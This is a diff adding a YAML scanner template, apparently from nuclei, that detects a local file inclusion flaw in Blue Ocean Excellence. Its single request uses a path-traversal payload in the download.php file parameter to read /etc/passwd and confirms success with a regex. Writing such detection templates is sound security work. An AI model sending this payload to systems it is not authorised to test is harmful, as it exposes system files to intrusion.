@@ -1,0 +1,30 @@
+id: blue-ocean-excellence-lfi
+name: Blue Ocean Excellence - Local File Inclusion
+author: pikpikcu
+severity: high
+description: Blue Ocean Excellence is vulnerable to local file inclusion.
+tags:
+- blue-ocean
+- lfi
+- vuln
+- nuclei
+references:
+- https://blog.csdn.net/qq_41901122/article/details/116786883
+info:
+  cwe-id: CWE-23
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /download.php?file=../../../../../etc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:toor:[x*]:0:0)
+  - type: status
+    status:
+    - 200
